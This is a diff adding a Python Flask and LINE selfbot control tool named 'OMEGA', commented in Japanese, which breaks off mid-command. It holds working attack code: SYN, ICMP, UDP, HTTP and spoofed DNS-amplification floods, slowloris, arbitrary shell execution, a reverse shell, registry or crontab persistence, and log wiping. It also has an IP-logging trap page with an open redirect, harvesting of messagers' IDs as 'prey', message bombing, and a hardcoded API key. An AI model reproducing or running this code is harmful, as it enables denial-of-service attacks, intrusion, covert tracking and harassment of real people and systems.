@@ -1,0 +1,977 @@
+<html>
+
+<pre><code>
+
+import sys
+import os
+import hmac
+import hashlib
+import base64
+import requests
+import subprocess
+import threading
+import time
+import random
+import platform
+import urllib.parse
+import urllib.request
+import socket
+import ssl
+import psutil
+import json
+import re
+import multiprocessing
+from flask import Flask, request, jsonify, send_from_directory, render_template_string
+from flask_cors import CORS
+from googletrans import Translator
+import google.generativeai as genai
+from PIL import ImageGrab
+
+# linepyライブラリから必要なクラスをインポート
+try:
+    from linepy import LINE, OEPoll
+except ImportError:
+    print("[-] linepy ライブラリが見つかりません。'pip install linepy' を実行してください。")
+    sys.exit(1)
+
+# ==========================================
+# 【1】構成設定・データベース初期化（完全統合）
+# ==========================================
+app = Flask(__name__)
+CORS(app)  # CORS対応（外部アクセス・ngrok対応）
+translator = Translator()
+
+# ★ 認証・制御用キー設定
+# 完全セルフボット化に伴い、LINE_ACCESS_TOKENおよびCHANNEL_SECRETによる公式Webhook通信は使用しません。
+# 代わりに、一般アカウントのAuth Tokenまたはメール認証を使用してLINEサーバーと直接常駐同期します。
+GEMINI_API_KEY = "AIzaSyAH-OiJEE3U7dwE_gIc6j7i6m0FbZ_wxjU"
+MASTER_ID = "Uc9a8132bde35688f48e65a584b0594c4"
+LIFF_ID = "2009892193-VMOAgcGM"
+
+# オプチャ防衛用：許可された有名ドメインリスト
+ALLOWED_DOMAINS = [
+    "youtube.com", "youtu.be", "twitter.com", "x.com", "instagram.com"
+]
+
+genai.configure(api_key=GEMINI_API_KEY)
+STATIC_DIR = "static"
+if not os.path.exists(STATIC_DIR):
+    os.makedirs(STATIC_DIR)
+
+# 設定・状態管理用永続化ファイル群
+CMD_FILE = "commands.json"
+USERS_FILE = "users.json"
+LOG_FILE = "command_logs.json"
+SCHED_FILE = "schedules.json"
+BACKUP_DIR = "backups"
+if not os.path.exists(BACKUP_DIR):
+    os.makedirs(BACKUP_DIR)
+
+def load_json(path, default):
+    if os.path.exists(path):
+        try:
+            with open(path, "r", encoding="utf-8") as f:
+                return json.load(f)
+        except:
+            return default
+    return default
+
+def save_json(path, data):
+    try:
+        with open(path, "w", encoding="utf-8") as f:
+            json.dump(data, f, ensure_ascii=False, indent=4)
+    except:
+        pass
+
+# 各種データの読み込み
+CUSTOM_CMDS = load_json(CMD_FILE, {})
+USER_LIST = load_json(USERS_FILE, [])
+CMD_LOGS = load_json(LOG_FILE, [])
+SCHEDULES = load_json(SCHED_FILE, [])
+BLACKLIST = load_json("blacklist.json", [])
+WHITELIST = load_json("whitelist.json", [])
+
+# 初期状態のFlex Messageテンプレート
+FLEX_STORAGE = {
+    "altText": "OMEGA通知",
+    "contents": {
+        "type": "bubble",
+        "body": {
+            "type": "box",
+            "layout": "vertical",
+            "contents": [{"type": "text", "text": "OMEGA System Online"}]
+        }
+    }
+}
+
+# グローバル制御フラグ
+AI_ENABLED = True
+STOP_SIGNAL = False
+LINE_COMMAND_ENABLED = True
+IP_LOGS = {}
+EVENT_LOGS = []
+active_tasks = {}
+RESTART_REQUESTED = False
+START_TIME = time.time()
+
+# ログ記録関数
+def log_command(user_id, command, result, timestamp=None):
+    global CMD_LOGS
+    if timestamp is None:
+        timestamp = time.strftime('%Y-%m-%d %H:%M:%S')
+    CMD_LOGS.append({
+        "timestamp": timestamp,
+        "user_id": user_id,
+        "command": command,
+        "result": result[:200]
+    })
+    if len(CMD_LOGS) > 1000:
+        CMD_LOGS = CMD_LOGS[-1000:]
+    save_json(LOG_FILE, CMD_LOGS)
+
+# ==========================================
+# 【2】サイバー攻撃（DDoSテスト）コアプロセスタスク定義
+# ==========================================
+# ※ メインスレッドを阻害しないよう、multiprocessingによる別プロセスで高負荷送信を行うための関数群です。
+# ※ scapyを使用する攻撃は、環境に scapy ライブラリおよびパケット送出権限が必要です。
+
+def run_syn_flood(ip, port):
+    try:
+        import scapy.all as scapy
+        while True:
+            scapy.send(scapy.IP(dst=ip)/scapy.TCP(dport=port, flags="S"), verbose=0)
+    except:
+        pass
+
+def run_icmp_flood(ip, size):
+    try:
+        import scapy.all as scapy
+        while True:
+            scapy.send(scapy.IP(dst=ip)/scapy.ICMP()/("X"*size), verbose=0)
+    except:
+        pass
+
+def run_post_flood(url):
+    while True:
+        try:
+            requests.post(url, data={"data": "flood"}, timeout=5)
+        except:
+            pass
+
+def run_dns_amp(target_ip, dns_server):
+    try:
+        import scapy.all as scapy
+        while True:
+            scapy.send(scapy.IP(src=target_ip, dst=dns_server)/scapy.UDP(dport=53)/scapy.DNS(rd=1, qd=scapy.DNSQR(qname="example.com")), verbose=0)
+    except:
+        pass
+
+def run_slowloris(ip, port):
+    sockets = []
+    try:
+        for _ in range(100):
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(4)
+            s.connect((ip, port))
+            s.send(b"GET / HTTP/1.1\r\n")
+            sockets.append(s)
+    except:
+        pass
+    while True:
+        for s in list(sockets):
+            try:
+                s.send(b"X-a: b\r\n")
+            except:
+                sockets.remove(s)
+        time.sleep(15)
+
+def run_l7_mix(url):
+    while True:
+        try:
+            requests.get(url, timeout=5)
+            requests.post(url, data={"data": "mix"}, timeout=5)
+        except:
+            pass
+
+def run_botnet_sim(ip, threads):
+    def run_sim():
+        while True:
+            try:
+                requests.get(f"http://{ip}", timeout=5)
+            except:
+                pass
+    for _ in range(threads):
+        threading.Thread(target=run_sim, daemon=True).start()
+# ==========================================
+# 【3】LIFF / Web インターフェース ＆ ハニートラップ
+# ==========================================
+LIFF_HTML = """
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OMEGA ALTIMA PANEL</title>
+    <style>
+        body { text-align: center; padding-top: 50px; background: #f0f2f5; font-family: 'Helvetica Neue', Arial, sans-serif; }
+        .container { background: white; max-width: 450px; margin: auto; padding: 30px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); }
+        h2 { font-size: 20px; color: #111; }
+        .btn { width: 100%; padding: 18px; font-size: 18px; font-weight: bold; cursor: pointer; background: #06C755; color: white; border: none; border-radius: 12px; transition: 0.2s; }
+        .btn:hover { background: #05b34c; }
+        .btn:disabled { background: #ccc; cursor: not-allowed; }
+        #status { margin-top: 20px; font-size: 14px; color: #666; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>OMEGA 送信管理パネル</h2>
+        <button id="sendBtn" class="btn" onclick="sendFlex()" disabled>同期中...</button>
+        <p id="status">LINE SDKを読み込んでいます...</p>
+    </div>
+    <script src="https://line-scdn.net"></script>
+    <script>
+        window.onload = function() {
+            liff.init({ liffId: '{{ l_id }}' }).then(() => {
+                if (!liff.isLoggedIn()) {
+                    liff.login();
+                } else {
+                    document.getElementById('sendBtn').disabled = false;
+                    document.getElementById('sendBtn').innerText = '送信先を選択する';
+                    document.getElementById('status').innerText = 'Botと同期済み';
+                }
+            });
+        };
+
+        async function sendFlex() {
+            const status = document.getElementById('status');
+            try {
+                const response = await fetch('/api/flex_data');
+                const data = await response.json();
+                const result = await liff.shareTargetPicker([
+                    {
+                        "type": "flex",
+                        "altText": data.altText,
+                        "contents": data.contents
+                    }
+                ]);
+                if (result) {
+                    status.innerText = '送信成功！';
+                }
+            } catch (err) {
+                alert('エラー: ' + err.message);
+            }
+        }
+    </script>
+</body>
+</html>
+"""
+
+@app.route("/")
+def index():
+    return render_template_string(LIFF_HTML, l_id=LIFF_ID)
+
+@app.route('/static/<path:filename>')
+def serve_static(filename):
+    return send_from_directory(STATIC_DIR, filename)
+
+@app.route("/admin", methods=["GET"])
+def admin_panel_route():
+    return send_from_directory('.', 'admin_panel.html')
+
+@app.route("/api/flex_data", methods=["GET"])
+def get_flex_api():
+    return jsonify(FLEX_STORAGE)
+
+@app.route("/api/status", methods=["GET"])
+def api_status():
+    return jsonify({
+        "ai_enabled": AI_ENABLED,
+        "users_count": len(USER_LIST),
+        "commands_count": len(CUSTOM_CMDS),
+        "master_id": MASTER_ID
+    })
+
+@app.route("/api/get_users", methods=["GET"])
+def api_get_users():
+    return jsonify({"total": len(USER_LIST), "users": USER_LIST})
+
+@app.route("/api/get_commands", methods=["GET"])
+def api_get_commands():
+    return jsonify(CUSTOM_CMDS)
+
+@app.route("/api/get_event_logs", methods=["GET"])
+def api_get_event_logs():
+    limit = request.args.get("limit", 100, type=int)
+    return jsonify({"status": "success", "logs": EVENT_LOGS[-limit:]})
+
+@app.route("/api/get_trap_logs", methods=["GET"])
+def api_get_trap_logs():
+    return jsonify({"status": "success", "trap_logs": IP_LOGS})
+
+@app.route("/api/get_logs", methods=["GET"])
+def api_get_logs():
+    limit = request.args.get("limit", 100, type=int)
+    return jsonify({"status": "success", "logs": CMD_LOGS[-limit:]})
+
+@app.route("/api/line_command_status", methods=["GET"])
+def api_line_command_status():
+    return jsonify({"enabled": LINE_COMMAND_ENABLED})
+
+@app.route("/api/toggle_line_commands", methods=["POST"])
+def api_toggle_line_commands():
+    global LINE_COMMAND_ENABLED
+    try:
+        data = request.json
+        LINE_COMMAND_ENABLED = data.get("enabled", True)
+        return jsonify({"status": "success", "enabled": LINE_COMMAND_ENABLED})
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+@app.route("/api/backup_config", methods=["POST"])
+def api_backup_config():
+    try:
+        timestamp = time.strftime('%Y%m%d_%H%M%S')
+        backup = {
+            "timestamp": timestamp,
+            "custom_cmds": CUSTOM_CMDS,
+            "user_list": USER_LIST,
+            "schedules": SCHEDULES
+        }
+        backup_file = os.path.join(BACKUP_DIR, f"backup_{timestamp}.json")
+        save_json(backup_file, backup)
+        return jsonify({"status": "success", "msg": f"バックアップ完了: {timestamp}", "file": backup_file})
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+@app.route("/api/export_config", methods=["GET"])
+def api_export_config():
+    try:
+        config = {
+            "custom_commands": CUSTOM_CMDS,
+            "user_list": USER_LIST,
+            "schedules": SCHEDULES,
+            "exported_at": time.strftime('%Y-%m-%d %H:%M:%S')
+        }
+        return jsonify(config)
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+@app.route("/t/<tid>")
+def logger_trap_page(tid):
+    """踏んだ標的の生IPとUser-Agentを引っ掛けるロガートラップ"""
+    log = f"[{time.strftime('%X')}] {request.remote_addr} | {request.headers.get('User-Agent')}"
+    if tid not in IP_LOGS:
+        IP_LOGS[tid] = []
+    IP_LOGS[tid].append(log)
+
+    page_message = request.args.get('msg', 'ページが正常に読み込まれました。しばらくお待ちください。')
+    redirect_url = request.args.get('next', 'https://google.com')
+
+    return f"""<!DOCTYPE html>
+<html lang='ja'>
+<head>
+    <meta charset='UTF-8'>
+    <meta name='viewport' content='width=device-width, initial-scale=1.0'>
+    <title>お待ちください</title>
+    <style>
+        body {{ margin: 0; min-height: 100vh; display: flex; align-items: center; justify-content: center; background: radial-gradient(circle at top left, #1f2a43 0%, #0d1524 55%, #04080f 100%); color: #f8f9fb; font-family: 'Segoe UI', Arial, sans-serif; }}
+        .card {{ width: min(92%, 720px); padding: 28px; border-radius: 24px; background: rgba(15, 26, 48, 0.95); border: 1px solid rgba(120, 160, 235, 0.16); box-shadow: 0 24px 80px rgba(0, 0, 0, 0.35); }}
+        .title {{ font-size: 2.2rem; margin-bottom: 10px; color: #82aaff; }}
+        .subtitle {{ color: #cfd6e5; margin-bottom: 24px; line-height: 1.6; }}
+        .info {{ background: rgba(21, 39, 74, 0.9); border-radius: 16px; padding: 18px; border: 1px solid rgba(130, 170, 255, 0.12); line-height: 1.8; }}
+        .info strong {{ display: inline-block; width: 120px; color: #b8d4ff; }}
+        .buttons {{ margin-top: 22px; display: flex; flex-wrap: wrap; gap: 10px; }}
+        .buttons a, .buttons button {{ padding: 12px 20px; border-radius: 999px; border: none; cursor: pointer; text-decoration: none; color: white; font-weight: 700; background: linear-gradient(135deg, #5d8bff 0%, #2d5ad8 100%); transition: transform 0.2s ease, opacity 0.2s ease; }}
+        .buttons a:hover, .buttons button:hover {{ transform: translateY(-2px); opacity: 0.96; }}
+        .footer {{ margin-top: 22px; color: #8ca5d1; font-size: 0.95rem; opacity: 0.9; }}
+    </style>
+</head>
+<body>
+    <div class='card'>
+        <div class='title'>お待ちください</div>
+        <div class='subtitle'>ページを読み込んでいます。しばらくお待ちください。</div>
+        <div class='info'>
+            <div><strong>読み込み時間:</strong> {time.strftime('%Y-%m-%d %H:%M:%S')}</div>
+            <div><strong>お知らせ:</strong> {page_message}</div>
+            <div><strong>ブラウザ情報:</strong> {request.headers.get('User-Agent')}</div>
+        </div>
+        <div class='buttons'>
+            <a href='{redirect_url}'>次へ進む</a>
+            <button onclick="location.reload()">再読み込み</button>
+        </div>
+        <div class='footer'>5秒後に自動的に遷移します。</div>
+    </div>
+    <script>setTimeout(function() {{ location.href = '{redirect_url}'; }}, 5000);</script>
+</body>
+</html>"""
+
+@app.route("/api/generate_code", methods=["POST"])
+def api_generate_code():
+    """AIで多言語コード生成してstaticへ保存"""
+    try:
+        data = request.json
+        prompt = data.get("prompt", "")
+        language = data.get("language", "python")
+        if not prompt:
+            return jsonify({"status": "error", "msg": "promptが必須"}), 400
+        
+        full_prompt = f"Generate {language} code for: {prompt}. Output ONLY the code, no explanations."
+        ai_response = genai.GenerativeModel('models/gemini-1.5-flash').generate_content(full_prompt).text
+        clean_code = re.sub(r'```.*?\n', '', ai_response).replace('```', '')
+        
+        ext_map = {"python": "py", "javascript": "js", "java": "java", "csharp": "cs", "bash": "sh", "sql": "sql", "html": "html"}
+        ext = ext_map.get(language, "txt")
+        filename = f"gen_{int(time.time() * 1000)}.{ext}"
+        filepath = os.path.join(STATIC_DIR, filename)
+        
+        with open(filepath, "w", encoding="utf-8") as f:
+            f.write(clean_code)
+        
+        return jsonify({
+            "status": "success",
+            "filename": filename,
+            "url": f"/static/{filename}",
+            "code": clean_code[:500] + "..." if len(clean_code) > 500 else clean_code
+        })
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+@app.route("/api/list_generated_codes", methods=["GET"])
+def api_list_generated_codes():
+    """生成されたコードファイル一覧"""
+    try:
+        files = [f for f in os.listdir(STATIC_DIR) if f.startswith("gen_")]
+        file_list = []
+        for f in sorted(files, reverse=True)[:50]:
+            filepath = os.path.join(STATIC_DIR, f)
+            file_list.append({
+                "filename": f,
+                "url": f"/static/{f}",
+                "size": os.path.getsize(filepath),
+                "time": time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(os.path.getmtime(filepath)))
+            })
+        return jsonify({"status": "success", "files": file_list, "total": len(file_list)})
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+@app.route("/api/execute_code", methods=["POST"])
+def api_execute_code():
+    """生成されたコード（Python/Bash）のバックグラウンドリモート実行"""
+    try:
+        data = request.json
+        filename = data.get("filename", "")
+        if not filename or not filename.startswith("gen_"):
+            return jsonify({"status": "error", "msg": "不正なファイル名"}), 400
+        
+        filepath = os.path.join(STATIC_DIR, filename)
+        if not os.path.exists(filepath):
+            return jsonify({"status": "error", "msg": "ファイルが見つかりません"}), 404
+        
+        if filename.endswith(".py"):
+            result = subprocess.run([sys.executable, filepath], capture_output=True, text=True, timeout=10)
+            output = result.stdout + ("\nERROR: " + result.stderr if result.stderr else "")
+        elif filename.endswith(".sh"):
+            result = subprocess.run(["bash", filepath], capture_output=True, text=True, timeout=10)
+            output = result.stdout + ("\nERROR: " + result.stderr if result.stderr else "")
+        else:
+            return jsonify({"status": "error", "msg": "この形式は実行できません"}), 400
+        
+        return jsonify({"status": "success", "output": output[:2000]})
+    except subprocess.TimeoutExpired:
+        return jsonify({"status": "success", "output": "ERROR: 実行タイムアウト（10秒）"}), 200
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+@app.route("/api/delete_code", methods=["POST"])
+def api_delete_code():
+    try:
+        data = request.json
+        filename = data.get("filename", "")
+        filepath = os.path.join(STATIC_DIR, filename)
+        if os.path.exists(filepath) and filename.startswith("gen_"):
+            os.remove(filepath)
+            return jsonify({"status": "success", "msg": "削除完了"})
+        return jsonify({"status": "error", "msg": "ファイル不適合"}), 400
+    except Exception as e:
+        return jsonify({"status": "error", "msg": str(e)}), 500
+
+
+# ====================================================================
+# 【4】セルフボット(linepy) 専用エミュレートハンドラー ＆ コマンドハブ
+# ====================================================================
+def emulated_webhook_handler(op):
+    """
+    従来のWebhook（公式API）依存ロジックを、一般垢セルフボットに完全マッピング。
+    MASTER_ID（あなたのアカウント）からLINEのチャット上で叫ばれた命令を処理します。
+    """
+    global AI_ENABLED, STOP_SIGNAL, FLEX_STORAGE, USER_LIST, CUSTOM_CMDS, EVENT_LOGS, RESTART_REQUESTED, BLACKLIST, WHITELIST, IP_LOGS
+    
+    # メッセージ受信イベント以外は無視
+    if op.type != 26:
+        return
+        
+    msg = op.message
+    raw_text = msg.text
+    uid = msg._from
+    target_id = msg.to  # 送信先（オプチャID / グループID / 個人MID）
+    
+    if not raw_text:
+        return
+        
+    cmd_args = raw_text.split()
+    primary_cmd = cmd_args[0] if cmd_args else ""
+
+    # トラップロガー用ダミー追跡（セルフボット用にデータを記録）
+    if uid not in IP_LOGS:
+        IP_LOGS[uid] = []
+    IP_LOGS[uid].append(f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] [LINE_POLL] Msg: {raw_text}")
+
+    # 未登録ターゲットの自動収集（新獲物捕捉）
+    if uid and uid != MASTER_ID and uid not in USER_LIST:
+        USER_LIST.append(uid)
+        save_json(USERS_FILE, USER_LIST)
+        try:
+            client.sendMessage(MASTER_ID, f"🕵️ 新獲物捕捉\nID: {uid}\nMSG: {raw_text}")
+        except:
+            pass
+
+    # 管理者（あなた）以外からの発言処理（身代わりAI応答またはACL制限）
+    if uid != MASTER_ID:
+        if uid in BLACKLIST:
+            return
+        if WHITELIST and uid not in WHITELIST:
+            return
+        if AI_ENABLED:
+            try:
+                ai_res = genai.GenerativeModel('models/gemini-1.5-flash').generate_content(raw_text).text
+                client.sendMessage(target_id, ai_res)
+            except:
+                pass
+        return
+
+    # これ以降は管理者（あなた）専用のコマンドライン処理
+    if not LINE_COMMAND_ENABLED or not raw_text.startswith('!'):
+        return
+
+    response_text = ""
+    
+    # ----------------------------------------------------
+    # コマンド分岐：制御・工作・システムリソース系
+    # ----------------------------------------------------
+    if primary_cmd == "!start":
+        AI_ENABLED = True
+        response_text = "▶️ AI ON"
+
+    elif primary_cmd == "!stop":
+        AI_ENABLED = False
+        response_text = "⏸ AI OFF"
+
+    elif primary_cmd == "!users":
+        response_text = f"👥 捕捉数: {len(USER_LIST)}人"
+
+    elif primary_cmd == "!uptime":
+        m, s = divmod(int(time.time() - START_TIME), 60)
+        h, m = divmod(m, 60)
+        response_text = f"⏱ Uptime: {h}h {m}m {s}s"
+
+    elif primary_cmd == "!status":
+        trap_count = sum(len(v) for v in IP_LOGS.values())
+        response_text = (
+            f"📊 System Status\n"
+            f"AI: {'ON' if AI_ENABLED else 'OFF'}\n"
+            f"LINE Cmd: {'ON' if LINE_COMMAND_ENABLED else 'OFF'}\n"
+            f"Users: {len(USER_LIST)}\n"
+            f"Commands: {len(CUSTOM_CMDS)}\n"
+            f"Traps: {len(IP_LOGS)} ({trap_count} entries)\n"
+            f"Tasks: {len(active_tasks)}"
+        )
+
+    elif primary_cmd == "!spec":
+        response_text = f"💻 {platform.system()} | {psutil.cpu_count()}C | {round(psutil.virtual_memory().total/(1024**3), 1)}GB"
+
+    elif primary_cmd == "!meminfo":
+        vm = psutil.virtual_memory()
+        response_text = f"🧠 RAM {round(vm.used / (1024**2),1)}MB/{round(vm.total/(1024**2),1)}MB ({vm.percent}%)"
+
+    elif primary_cmd == "!diskinfo":
+        du = psutil.disk_usage('.')
+        response_text = f"💽 Disk {round(du.used/(1024**3),1)}GB/{round(du.total/(1024**3),1)}GB ({du.percent}%)"
+
+    elif primary_cmd == "!netstat":
+        response_text = f"🌐 netstat: {len(psutil.net_connections())} connections"
+
+    elif primary_cmd == "!ps":
+        procs = [f"{p.info['name']} ({p.info['cpu_percent']}%)" for p in sorted(psutil.process_iter(['name', 'cpu_percent']), key=lambda x: x.info['cpu_percent'], reverse=True)[:10]]
+        response_text = "📑 Procs:\n" + "\n".join(procs)
+
+    # ----------------------------------------------------
+    # コマンド分岐：ファイル操作・ハッキング・Persist系
+    # ----------------------------------------------------
+    elif primary_cmd == "!cmd":
+        try:
+            shell_cmd = " ".join(cmd_args[1:])
+            result = subprocess.run(shell_cmd, shell=True, capture_output=True, text=True, timeout=15)
+            output = (result.stdout + result.stderr).strip() or "OK"
+            response_text = f"💻 {shell_cmd}\n{output[:1000]}"
+        except Exception as e:
+            response_text = f"❌ エラー: {e}"
+
+    elif primary_cmd == "!ls":
+        try:
+            target = cmd_args[1] if len(cmd_args) > 1 else "."
+            response_text = f"📁 {target}: {', '.join(os.listdir(target)[:30])}"
+        except Exception as e:
+            response_text = f"❌ エラー: {e}"
+
+    elif primary_cmd == "!cat":
+        try:
+            with open(cmd_args[1], 'r', encoding='utf-8', errors='ignore') as f:
+                response_text = f"📄 {cmd_args[1]}:\n{f.read(1200)}"
+        except Exception as e:
+            response_text = f"❌ エラー: {e}"
+
+    elif primary_cmd == "!tail":
+        try:
+            path = cmd_args[1]
+            lines = int(cmd_args[2]) if len(cmd_args) > 2 else 20
+            with open(path, 'r', encoding='utf-8', errors='ignore') as f:
+                response_text = f"📄 tail {path}:\n" + '\n'.join(f.read().splitlines()[-lines:])
+        except Exception as e:
+            response_text = f"❌ エラー: {e}"
+
+    elif primary_cmd == "!download":
+        try:
+            url = cmd_args[1]
+            filename = cmd_args[2] if len(cmd_args) > 2 else os.path.basename(urllib.parse.urlparse(url).path) or f"download_{int(time.time())}.bin"
+            filepath = os.path.join(STATIC_DIR, filename)
+            with open(filepath, "wb") as f:
+                f.write(requests.get(url, timeout=20).content)
+            response_text = f"📥 ダウンロード完了: /static/{filename}"
+        except Exception as e:
+            response_text = f"❌ エラー: {e}"
+
+    elif primary_cmd == "!rev":
+        try:
+            lhost, lport = cmd_args[1], int(cmd_args[2])
+            def rev_shell():
+                s = socket.socket()
+                s.connect((lhost, lport))
+                for i in range(3): os.dup2(s.fileno(), i)
+                subprocess.call(["/bin/sh" if platform.system() != "Windows" else "cmd.exe", "-i"])
+            threading.Thread(target=rev_shell, daemon=True).start()
+            response_text = f"🔌 Rev Shell接続開始 -> {lhost}:{lport}"
+        except: response_text = "❌ !rev [Host] [Port]"
+
+    elif primary_cmd == "!persist":
+        try:
+            path = os.path.abspath(__file__)
+            if platform.system() == "Windows":
+                subprocess.run(f'reg add "HKCU\\Software\\Microsoft\\Windows\\Run" /v "OMEGA" /t REG_SZ /d "{sys.executable} {path}" /f', shell=True)
+            else:
+                os.system(f'(crontab -l ; echo "@reboot {sys.executable} {path}") | crontab -')
+            response_text = "⚓ Persist OK"
+        except: response_text = "❌ Persist Error"
+
+    elif primary_cmd == "!wipe":
+        if platform.system() == "Windows": os.system("wevtutil cl System")
+        else: os.system("rm -rf /var/log/*.log; history -c")
+        response_text = "🧼 Wipe OK"
+
+    elif primary_cmd == "!kill":
+        try:
+            psutil.Process(int(cmd_args[1])).terminate()
+            response_text = f"☠️ PID {cmd_args[1]} terminated"
+        except: response_text = "❌ !kill [PID]"
+
+    elif primary_cmd == "!killall":
+        try:
+            name, killed = cmd_args[1], 0
+            for proc in psutil.process_iter(['name']):
+                if proc.info['name'] and name.lower() in proc.info['name'].lower():
+                    proc.terminate(); killed += 1
+            response_text = f"☠️ killall {name}: {killed} procs"
+        except: response_text = "❌ !killall [name]"
+
+    # ----------------------------------------------------
+    # コマンド分岐：サイバー攻撃（ストレステスト）系
+    # ----------------------------------------------------
+    elif primary_cmd == "!stop_all":
+        for p in active_tasks.values(): p.terminate()
+        active_tasks.clear(); STOP_SIGNAL = True
+        response_text = "🛑 全ての攻撃タスクを強制停止しました"
+
+    elif primary_cmd == "!syn_flood" and len(cmd_args) == 3:
+        p = multiprocessing.Process(target=run_syn_flood, args=(cmd_args[1], int(cmd_args[2])))
+        p.start(); active_tasks[f"syn_{cmd_args[1]}"] = p
+        response_text = f"⚡ SYN Flood プロセス展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!icmp_flood" and len(cmd_args) == 3:
+        p = multiprocessing.Process(target=run_icmp_flood, args=(cmd_args[1], int(cmd_args[2])))
+        p.start(); active_tasks[f"icmp_{cmd_args[1]}"] = p
+        response_text = f"💥 ICMP Flood プロセス展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!post_flood" and len(cmd_args) == 2:
+        p = multiprocessing.Process(target=run_post_flood, args=(cmd_args[1],))
+        p.start(); active_tasks[f"post_{cmd_args[1]}"] = p
+        response_text = f"🌊 HTTP POST Flood プロセス展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!dns_amp" and len(cmd_args) == 3:
+        p = multiprocessing.Process(target=run_dns_amp, args=(cmd_args[1], cmd_args[2]))
+        p.start(); active_tasks[f"dns_{cmd_args[1]}"] = p
+        response_text = f"📡 DNS Amplification プロセス展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!slowloris" and len(cmd_args) == 3:
+        p = multiprocessing.Process(target=run_slowloris, args=(cmd_args[1], int(cmd_args[2])))
+        p.start(); active_tasks[f"slow_{cmd_args[1]}"] = p
+        response_text = f"⏳ Slowloris プロセス展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!l7_mix" and len(cmd_args) == 2:
+        p = multiprocessing.Process(target=run_l7_mix, args=(cmd_args[1],))
+        p.start(); active_tasks[f"l7_{cmd_args[1]}"] = p
+        response_text = f"🌪️ L7 Mixed攻撃 プロセス展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!botnet_sim" and len(cmd_args) == 3:
+        p = multiprocessing.Process(target=run_botnet_sim, args=(cmd_args[1], int(cmd_args[2])))
+        p.start(); active_tasks[f"bot_{cmd_args[1]}"] = p
+        response_text = f"🤖 Botnetシミュレータ展開: {cmd_args[1]}"
+
+    elif primary_cmd == "!nuke":
+        try:
+            STOP_SIGNAL = False
+            for _ in range(50):
+                threading.Thread(target=lambda: [requests.get(cmd_args[1], timeout=5) for _ in iter(lambda: STOP_SIGNAL, True)], daemon=True).start()
+            response_text = f"☢️ HTTP NUKE展開: {cmd_args[1]}"
+        except: response_text = "❌ !nuke [URL]"
+
+    elif primary_cmd == "!udp":
+        try:
+            ip, port, STOP_SIGNAL = cmd_args[1], int(cmd_args[2]), False
+            def udp_flood():
+                sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                while not STOP_SIGNAL: sock.sendto(os.urandom(1024), (ip, port))
+            threading.Thread(target=udp_flood, daemon=True).start()
+            response_text = f"🚀 UDP Flood スレッド展開: {ip}:{port}"
+        except: response_text = "❌ !udp [IP] [PORT]"
+
+    # ----------------------------------------------------
+    # コマンド分岐：精密爆撃・一斉告知・配信系
+    # ----------------------------------------------------
+    elif primary_cmd == "!spam":
+        try:
+            count, msg_text = int(cmd_args[1]), " ".join(cmd_args[2:])
+            threading.Thread(target=lambda: [client.sendMessage(target_id, msg_text) for _ in range(count)], daemon=True).start()
+            response_text = f"🔥 現在のトークルームへ {count}件の精密連投を展開。"
+        except: response_text = "❌ !spam [回数] [内容]"
+
+    elif primary_cmd == "!bomb":
+        try:
+            bomb_target, count, msg_text = cmd_args[1], int(cmd_args[2]), " ".join(cmd_args[3:])
+            threading.Thread(target=lambda: [client.sendMessage(bomb_target, msg_text) for _ in range(count)], daemon=True).start()
+            response_text = f"🚀 標的 {bomb_target} へ {count}件の遠隔爆撃を展開。"
+        except: response_text = "❌ !bomb [MID] [回数] [内容]"
+
+    elif primary_cmd in ["!bc", "!broadcast"]:
+        try:
+            bc_msg = raw_text.split(None, 1)[1]
+            def bc_task():
+                for user in USER_LIST:
+                    try: client.sendMessage(user, f"📢 OMEGA放送:\n{bc_msg}"); time.sleep(0.05)
+                    except: pass
+            threading.Thread(target=bc_task, daemon=True).start()
+            response_text = "✅ 捕捉ユーザー全員への一斉配信を開始しました。"
+        except: response_text = "❌ !bc [メッセージ]"
+
+    # ----------------------------------------------------
+    # コマンド分岐：エンタメ・情報工作・ACL管理系
+    # ----------------------------------------------------
+    elif primary_cmd == "!send_flex":
+        try:
+            # セルフボットからFlex Messageを直接送信
+            client.sendMessage(target_id, FLEX_STORAGE.get("altText", "OMEGA通知"), contentMetadata={'flex': json.dumps(FLEX_STORAGE.get("contents"))}, contentType=0)
+            response_text = f"✅ Flex送信完了: {target_id}"
+        except Exception as e: response_text = f"❌ エラー: {e}"
+
+    elif primary_cmd == "!extract":
+        try:
+            json_match = re.search(r'\{.*\}', raw_text, re.DOTALL)
+            if json_match:
+                extracted_json = json.loads(json_match.group(0))
+                FLEX_STORAGE["contents"] = extracted_json
+                response_text = f"✅ JSON抽出完了\n\n【シミュレータ形式】\n{json.dumps(extracted_json, ensure_ascii=False, indent=2)[:800]}..."
+            else: response_text = "❌ JSONデータが見つかりませんでした。"
+        except Exception as e: response_text = f"❌ 変換失敗: {e}"
+
+    elif primary_cmd == "!gen_code":
+        try:
+            prompt_content = " ".join(cmd_args[1:])
+            ai_code = genai.GenerativeModel('models/gemini-1.5-flash').generate_content(f"Output ONLY code for: {prompt_content}").text
+            clean_code = re.sub(r'```.*?\n', '', ai_code).replace('```', '')
+            filename = f"gen_{random.randint(1000,9999)}.txt"
+            with open(os.path.join(STATIC_DIR, filename), "w", encoding="utf-8") as f: f.write(clean_code)
+            response_text = f"✅ コード生成完了:\n/static/{filename}"
+        except: response_text = "❌ 生成失敗。"
+
+    elif primary_cmd == "!ss":
+        try:
